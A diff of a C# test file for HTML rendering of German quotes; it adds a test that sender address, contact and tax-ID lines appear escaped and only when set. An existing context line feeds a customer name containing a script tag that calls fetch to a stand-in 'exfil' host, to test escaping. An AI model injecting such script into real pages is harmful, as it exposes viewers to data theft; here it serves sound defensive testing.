@@ -9,10 +9,10 @@ public static class QuoteHtmlTests
     private static Model Basis(
         bool draft = false, bool smallBusiness = false, int taxRate = 19,
         string customer = "Familie Sanft", string? title = null, string? notes = null,
-        IReadOnlyList<LineView>? lines = null)
+        IReadOnlyList<LineView>? lines = null, Sender? sender = null)
         => new("Heizungsbau Andersen", 7, draft, new DateOnly(2026, 7, 25),
             customer, "Musterweg 1, 20095 Hamburg", title, notes, taxRate, smallBusiness,
-            lines ?? [new LineView("Wärmetauscher tauschen", 1m, 15000)]);
+            lines ?? [new LineView("Wärmetauscher tauschen", 1m, 15000)], sender);
 
     public static IEnumerable<(string, Action)> All => new (string, Action)[]
     {
@@ -71,6 +71,30 @@ public static class QuoteHtmlTests
             var html = Render(Basis(customer: "<script>fetch('http://exfil')</script>"));
             Assert.False(html.Contains("<script"));
             Assert.False(System.Text.RegularExpressions.Regex.IsMatch(html, @"(src|href)\s*=\s*[""']?https?:"));
+        }),
+
+        ("Absender (D1c): Anschrift/Kontakt im Kopf, Steuer-IDs im Fuß — nur was gesetzt ist, escaped", () =>
+        {
+            var voll = Render(Basis(sender: new Sender(
+                "Handwerkerweg 5 & Co", "20095", "Hamburg", "040 123", "info@betrieb.de",
+                "DE123456789", "12/345/67890")));
+            Assert.True(voll.Contains("Handwerkerweg 5 &amp; Co"), "Straße escaped im Kopf");
+            Assert.True(voll.Contains("20095 Hamburg"));
+            Assert.True(voll.Contains("Tel. 040 123"));
+            Assert.True(voll.Contains("info@betrieb.de"));
+            Assert.True(voll.Contains("USt-IdNr.: DE123456789"));
+            Assert.True(voll.Contains("Steuernr.: 12/345/67890"));
+
+            // Ohne Absender: keine Absenderzeilen, keine Steuer-IDs.
+            var ohne = Render(Basis(sender: null));
+            Assert.False(ohne.Contains("class=\"absender-zeile\""));
+            Assert.False(ohne.Contains("USt-IdNr."));
+
+            // Teilweise gesetzt: nur Ort, kein Telefon/keine IDs.
+            var teil = Render(Basis(sender: new Sender(null, "20095", "Hamburg", null, null, null, null)));
+            Assert.True(teil.Contains("20095 Hamburg"));
+            Assert.False(teil.Contains("Tel. "));
+            Assert.False(teil.Contains("USt-IdNr."));
         }),
 
         ("Betreff/Notiz: erscheinen nur wenn gesetzt", () =>
